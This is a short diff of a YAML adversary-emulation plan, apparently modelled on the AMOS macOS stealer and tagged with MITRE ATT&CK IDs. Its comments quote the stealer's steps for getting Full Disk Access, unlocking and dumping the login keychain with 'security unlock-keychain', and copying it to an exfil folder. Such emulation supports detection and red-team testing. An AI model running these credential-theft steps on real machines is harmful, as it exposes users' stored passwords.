@@ -171,9 +171,9 @@ steps:
   # T1555.001 — request Full Disk Access to reach ~/Library/Keychains/login.keychain-db
   - module: tcc_fda
 
-  # T1555.001 — unlock and dump the keychain with the captured password
+  # T1555.001 — unlock and dump the keychain
   # AMOS: security unlock-keychain -p <pass> login.keychain-db
-  - module: cred_keychain
+  - include: keychain_access.yaml
 
   # T1555.001/T1074.001 - discover keychain databases beneath explicit roots
   # AMOS: cp login.keychain-db to exfil/Keychain/kc.db before archiving
